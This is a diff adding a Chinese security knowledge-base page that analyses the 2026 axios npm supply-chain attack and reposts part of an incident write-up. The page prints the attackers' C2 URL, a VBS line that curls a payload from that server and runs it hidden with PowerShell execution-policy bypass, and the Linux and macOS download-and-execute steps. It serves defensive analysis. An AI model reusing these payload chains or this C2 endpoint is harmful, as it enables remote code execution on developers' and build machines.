@@ -1,0 +1,388 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>axios 供应链投毒事件：安装即刻触发 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>axios 供应链投毒事件：安装即刻触发</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：axios-供应链投毒事件：安装即刻触发</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-04-01
+ · 作者：nakan0j · <a href="https://xz.aliyun.com/news/91895" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">WEB安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：LotL攻击、防御规避        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景
+axios 是最受欢迎的 JavaScript HTTP 客户端库，周下载量超 1 亿次、年下载量超 36 亿次。2026 年 3 月 31 日，攻击者劫持 axios 核心维护者的 npm 账户（并将邮箱改为 ProtonMail 匿名地址），绕过正常 GitHub Actions CI/CD 流程，用 npm CLI 手动发布恶意版本 axios@1.14.1 与 axios@0.30.4。这两个版本在安装阶段即通过新增恶意依赖 plain-crypto-js@4.2.1 的 postinstall 脚本拉取并执行二阶段载荷（RAT），影响开发者本机、CI 构建机等大量环境。
+
+- 时间线
+2026-03-27 19:01 UTC：axios@1.14.0 正常发布；2026-03-30：plain-crypto-js@4.2.0 发布，随后 4.2.1 携带恶意 postinstall 上线；2026-03-31 00:21 UTC：axios@1.14.1 发布并注入依赖 plain-crypto-js@^4.2.1；01:00 UTC：axios@0.30.4 同样注入；约 03:15 UTC：两个恶意版本被 npm 下架，latest 回退至 1.14.0；03:25 UTC：npm 对 plain-crypto-js 启动 security hold；04:26 UTC：发布安全占位包 plain-crypto-js@0.0.1-security.0 完成替换。
+
+- 攻击原理
+典型的 npm 供应链投毒：攻击者不修改 axios 主体运行时代码（dist/axios.js、index.js 等哈希与上一版本完全一致），仅在 package.json 中新增一项正常版本中不存在的依赖 plain-crypto-js@^4.2.1。npm install 解析该依赖后进入其目录并自动执行 postinstall 生命周期脚本（node setup.js），setup.js 经两层混淆（字符串反转+base64 解码、异或处理）解出 C2 地址 http://sfrclak.com:8000/6202033，按平台拉取并执行二阶段载荷。整个攻击在安装动作本身即被触发，无需受害者运行任何业务代码。
+
+- 攻击详情
+setup.js 解出的关键字符串包括 child_process、os、fs、win32、darwin、.ps1、.vbs 及三个平台 POST 标识（product0/1/2），表明攻击者为不同平台定制了执行链：
+Windows 链：通过 where powershell 定位 PowerShell 并复制为 %PROGRAMDATA%\wt.exe，在 %TEMP% 写入 VBS，由 WScript.Shell 隐藏启动 cmd.exe，用 curl 向 C2 POST product1 拉取载荷保存为 .ps1，再以 PowerShell 隐藏执行后删除脚本；
+macOS 链：写入 AppleScript，用 curl 下载二进制至伪装路径 /Library/Caches/com.apple.act.mond（模仿 Apple 反向域名命名风格），chmod 770 后经 /bin/zsh -c 后台执行并删除临时脚本；
+Linux 链：curl 下载 /tmp/ld.py 后以 nohup python3 后台执行——明确针对以 Linux 为默认平台的 CI/CD 构建 runner。
+
+- 攻击特征
+1) LotL（Living off the Land）特征显著：三条平台链全程仅调用系统自带合法工具——Windows 的 WScript/VBS、cmd、curl、PowerShell，macOS 的 osascript/AppleScript、curl、chmod、zsh、nohup，Linux 的 curl、python3，第一阶段未投递任何自定义攻击工具，完全依赖目标主机既有二进制完成下载与执行，符合 LotL 攻击范式；
+2) 防御规避手段密集且成体系：执行侧使用 -ep bypass 绕过 PowerShell 执行策略、-w hidden 隐藏窗口、VBS Run 参数 0,False 隐藏启动、nohup 配合输出重定向 /dev/null 实现静默后台运行；反取证侧 setup.js 执行完毕后自删除、删除恶意 package.json、并将干净的 package.md 重命名回 package.json，使事后检查 node_modules 只能看到正常包假象；伪装侧将 PowerShell 复制为 wt.exe 改名执行、二进制落地于系统级缓存目录并模仿 Apple 命名风格、恶意依赖 plain-crypto-js 携带真实 crypto 源码与仿正常开源包的 README/homepage、且 axios 主代码零改动以规避基于 diff 的审计——安全人员仅 diff dist/ 或 lib/ 几乎发现不了异常；
+3) 传播与触发特性：利用安装行为本身作为触发点（npm install/npm ci/pnpm install 均触发），借助 axios 巨大下载量在 CI、构建机和开发者本机快速扩散，比普通漏洞更隐蔽；
+4) 文章还提供了本地安全模拟复现（对照包/投毒包/触发依赖/三个受害者目录及 --ignore-scripts 阻断验证），验证了 postinstall 触发机制与 --ignore-scripts 的缓解效果，可作为主机侧防护与检测该类攻击的参考。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:27:22</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>axios-供应链投毒事件：安装即刻触发</p>
+    <div class="analysis" style="white-space:pre-wrap;">前言
+Axios
+是最受欢迎的 JavaScript HTTP 客户端库，每周下载量超过 1 亿次，年下载量超 36 亿次，而2026 年 3 月 31 日，攻击者利用窃取或泄露的
+npm
+发布凭证，向官方仓库推送了恶意版本
+0.30.4
+和
+1.14.1
+axios@1.14.1
+axios@0.30.4
+这两个版本在安装阶段会通过新增的恶意依赖触发
+postinstall
+脚本，进一步拉取并执行二阶段载荷,由于
+axios
+的下载量极大，这种只改发布包、不改运行时代码的攻击方式比普通漏洞更隐蔽，也更容易在 CI、构建机和开发者本机上扩散
+一、事件概览
+攻击者先是劫持了一位
+axios
+核心维护者的
+npm
+账户，再把邮箱修改为
+ProtonMail
+匿名地址，绕过正常的GitHub Actions CI/CD流程，直接使用
+npm CLI
+手动发布了恶意版本
+axios@1.14.1
+和
+axios@0.30.4
+当用户或 CI想安装这两个版本执行
+npm install
+时就会触发恶意代码
+核心影响
+攻击链是：安装恶意
+axios 版本 -&gt; 自动安装 plain-crypto-js@4.2.1 -&gt; 执行 node setup.js -&gt; 按平台从http://sfrclak.com:8000/6202033 拉取二阶段载荷
+样本显示其分别针对
+Windows、macOS、Linux `准备了不同执行链：
+Windows：VBS + PowerShell
+隐藏执行
+macOS：AppleScript
+下载并后台运行二进制
+Linux：下载
+/tmp/ld.py
+并用
+python3
+后台执行
+二、时间线梳理
+大致时间如下：
+2026-03-27 19:01 UTC（2026-03-28 03:01）
+axios@1.14.0
+正常发布
+2026-03-30 05:57 UTC（2026-03-30 13:57）
+plain-crypto-js@4.2.0
+发布
+2026-03-30 23:59 UTC（2026-03-31 07:59）
+plain-crypto-js@4.2.1
+发布，带上了恶意 postinstall，也就是实际投毒版本
+2026-03-31 00:21 UTC（2026-03-31 08:21）
+axios@1.14.1
+被发布到 npm，并注入依赖 plain-crypto-js@^4.2.1
+2026-03-31 01:00 UTC（2026-03-31 09:00）
+axios@0.30.4
+被发布，做了同样的注入
+2026-03-31 约 03:15 UTC（2026-03-31 11:15）
+axios@1.14.1
+和
+axios@0.30.4
+被 npm 下架，latest 回退到 1.14.0
+2026-03-31 03:25 UTC（2026-03-31 11:25）
+npm 对 plain-crypto-js 启动 security hold
+2026-03-31 04:26 UTC（2026-03-31 12:26）
+npm 发布安全占位包
+plain-crypto-js@0.0.1-security.0
+，正式替换恶意包
+三、攻击链分析
+1. 恶意改动并不在
+axios
+主代码里
+对比缓存样本可以看到：
+axios@1.14.1
+与
+axios@1.14.0
+的
+dist/axios.js
+、
+dist/axios.min.js
+、
+index.js
+哈希一致
+axios@0.30.4
+与
+axios@0.30.3
+的对应文件哈希也一致
+这说明攻击者没有修改
+axios
+的主体运行时代码，而是只改了发布清单
+2. 真正的改动出现在
+package.json
+npm
+包可以在
+package.json
+中定义生命周期脚本，例如
+preinstall
+、
+install
+、
+postinstall
+当执行
+npm install
+时，这些脚本会自动运行
+而恶意版本
+package.json
+中都多了一项依赖：
+axios@1.14.1
+这项依赖在正常版本中并不存在，也没有在
+axios
+源码中被引用,它的唯一作用，就是把安装过程转交给一个恶意包
+axios@1.14.0
+axios@0.30.4
+也是同样的思路
+axios@0.30.4
+axios@0.30.3
+3. 恶意依赖通过
+postinstall
+触发
+plain-crypto-js@4.2.1/package.json
+中存在如下脚本：
+完整安装链：
+安装
+axios@1.14.1
+/
+0.30.4
+npm
+自动解析
+plain-crypto-js@^4.2.1
+npm
+进入
+node_modules/plain-crypto-js
+npm
+执行
+postinstall
+Node 运行
+setup.js
+setup.js
+按平台拉取并执行二阶段载荷
+这意味着只是进行安装操作就已经触发恶意代码了
+四、
+setup.js
+的利用过程拆解
+1. 入口与混淆方式
+setup.js
+是一个压缩成单行的混淆脚本，它大致使用了两层处理：
+_trans_2
+：反转字符串、替换
+_
+为
+=
+、再做
+base64
+解码
+_trans_1
+：在解码结果上再做一层异或处理
+入口函数最终执行的是：
+_entry(&#34;6202033&#34;)
+结合字符串解码结果，最终拼出的
+C2
+地址为：
+http://sfrclak.com:8000/6202033
+2. 解出的关键字符串
+本地解码结果中最重要的几项如下：
+child_process
+os
+fs
+http://sfrclak.com:8000/
+win32
+darwin
+package.json
+package.md
+.ps1
+.vbs
+以及三个平台使用的 POST 标识：
+packages.npm.org/product0
+packages.npm.org/product1
+packages.npm.org/product2
+这些字符串非常关键，因为它们表明攻击者并不是只做一份脚本通吃，而是已经为不同平台准备好了不同的下载和执行方式
+五、三条分平台利用链
+1.
+Windows：VBS + curl + PowerShell
+Windows 分支会生成一个临时
+.vbs
+文件，内容核心如下：
+Set objShell = CreateObject(&#34;WScript.Shell&#34;)
+
+objShell.Run &#34;cmd.exe /c curl -s -X POST -d &#34;&#34;packages.npm.org/product1&#34;&#34; &#34;&#34;SCR_LINK&#34;&#34; &gt; &#34;&#34;PS_PATH&#34;&#34; &amp; &#34;&#34;PS_BINARY&#34;&#34; -w hidden -ep bypass -file &#34;&#34;PS_PATH&#34;&#34; &#34;&#34;SCR_LINK&#34;&#34; &amp; del &#34;&#34;PS_PATH&#34;&#34; /f&#34;, 0, False
+利用过程可以拆成 6 步：
+通过
+where powershell
+找到
+PowerShell
+路径
+把
+PowerShell
+复制到
+%PROGRAMDATA%\wt.exe
+在
+%T
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
